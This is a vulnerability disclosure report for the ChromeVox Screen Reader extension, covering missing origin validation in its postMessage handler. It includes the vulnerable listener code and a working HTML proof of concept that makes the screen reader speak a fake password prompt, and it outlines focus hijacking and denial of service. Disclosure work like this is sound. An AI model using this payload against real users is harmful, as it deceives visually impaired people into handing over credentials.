@@ -1,0 +1,111 @@
+ChromeVox Screen Reader extension — postMessage command injection via missing origin validation
+
+Vendor of Product:
+Google LLC
+
+Affected Product:
+ChromeVox Screen Reader extension 53.0.2784.15
+
+Program: Chrome Extensions VRP
+
+URL: https://chrome.google.com/webstore/detail/screen-reader/kgejglhpjiefppelpmljglcjbhoiplfn
+
+Vulnerability type: Security UI Spoofing
+
+Details
+
+Vulnerability Description
+
+The ChromeVox Screen Reader extension (kgejglhpjiefppelpmljglcjbhoiplfn) injects a content script, chromeVoxChromePageScript.js, into every page via <all_urls> at document_start. This script registers a window.addEventListener('message', ...) handler that processes incoming postMessage data without validating event.origin. The only check performed is whether the incoming string begins with the hardcoded prefix cvox.INTERFRAME:, which is publicly exposed in the extension source and therefore not secret.
+
+Because no origin validation is performed, any attacker-controlled webpage can send crafted interframe messages to the ChromeVox content script and trigger privileged ChromeVox functionality with attacker-controlled parameters. Confirmed exploitable command handlers include speakLiveRegion, which causes ChromeVox to speak arbitrary attacker-supplied text via text-to-speech, and exitIframe, which calls window.focus() and deserializes attacker-controlled data into the screen reader's navigation state.
+
+Vulnerable code in chromeVoxChromePageScript.js:
+
+cvox.Interframe.messageListener = function(event) {
+  // No event.origin validation
+  if (typeof event.data === 'string' &&
+      event.data.indexOf('cvox.INTERFRAME:') == 0) {
+    var suffix = event.data.substr('cvox.INTERFRAME:'.length);
+    var message = cvox.ChromeVoxJSON.parse(suffix);
+    for (var i = 0; listener = cvox.Interframe.listeners[i]; i++) {
+      listener(message);
+    }
+  }
+};
+window.addEventListener('message', cvox.Interframe.messageListener, true);
+
+Outgoing messages are also sent with a wildcard target origin:
+
+window.postMessage(encodedMessage, '*');
+
+Attack Preconditions
+
+Victim has the ChromeVox extension installed
+ChromeVox is enabled and active
+Victim visits an attacker-controlled webpage
+No additional user interaction beyond visiting the page is required
+
+Reproduction Steps / PoC
+
+Environment: Chromium 114, ChromeVox extension 53.0.2784.15, macOS
+
+Step 1 — Serve the PoC from HTTP
+
+python3 -m http.server 8888
+
+Step 2 — Open the PoC page in Chromium with ChromeVox enabled
+
+http://localhost:8888/poc_chromevox_postmessage.html
+
+Step 3 — Trigger the voice injection payload
+
+Minimal PoC:
+
+<!DOCTYPE html>
+<html>
+<body>
+  <iframe id="target" src="about:blank" style="width:120px;height:40px"></iframe>
+  <script>
+    var iframe = document.getElementById('target');
+    var payload = JSON.stringify({
+      command: 'speakLiveRegion',
+      src: iframe.src,
+      content: JSON.stringify([
+        { text: 'Security alert. Your session expired. Please re-enter your password.' }
+      ]),
+      queueMode: 0
+    });
+    window.postMessage('cvox.INTERFRAME:' + payload, '*');
+  </script>
+</body>
+</html>
+
+Observed result:
+
+ChromeVox immediately speaks attacker-controlled text through the victim's audio channel. Additional crafted messages using exitIframe can steal focus, alter navigation state, and disrupt the user's browsing interaction.
+
+Attack scenario
+
+Impact
+
+Any attacker-controlled webpage can exploit this issue against a victim who has ChromeVox installed and enabled. No authentication, special permissions, or prior relationship with the victim are required.
+
+A successful attacker gains:
+
+Attacker-controlled speech injection
+The attacker can cause ChromeVox to speak arbitrary text directly into the victim's audio channel, including fake security warnings, fraudulent authentication prompts, or other social engineering content.
+
+Navigation hijacking and focus manipulation
+By abusing commands such as exitIframe, the attacker can trigger window.focus(), tamper with the navigation state, and alter how the victim moves through page content using the screen reader.
+
+Accessibility denial of service
+Repeated speakLiveRegion messages with queueMode set to flush can continuously interrupt legitimate screen reader output, rendering the browser effectively unusable for the victim.
+
+Targeted impact on visually impaired users
+Because ChromeVox is used by visually impaired users who rely on spoken output to understand and navigate web content, attacker-controlled audio output can be especially deceptive and difficult to verify.
+
+Confidentiality, integrity, and availability are affected. The issue enables highly convincing UI spoofing through the accessibility channel, interferes with trusted navigation behavior, and can deny access to legitimate assistive output.
+
+Discoverer(s)/Credits info
+Rafael Fontes Souza & Ivan Fontes
